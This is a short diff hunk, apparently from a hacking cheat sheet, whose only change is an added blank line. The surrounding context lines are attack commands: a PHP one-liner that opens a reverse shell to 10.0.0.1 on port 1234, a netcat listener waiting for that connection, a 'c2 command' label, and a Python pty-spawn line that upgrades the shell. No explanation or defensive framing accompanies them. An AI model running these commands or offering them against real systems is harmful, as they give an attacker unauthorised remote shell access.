@@ -25,6 +25,7 @@ php -r '$sock=fsockopen("10.0.0.1",1234);exec("/bin/sh -i <&3 >&3 2>&3");'
 
      nc -lvnp 1234
 c2 command
+
      python -c "import pty;pty.spawn(\"/bin/bash\")")`
 
 control-Z
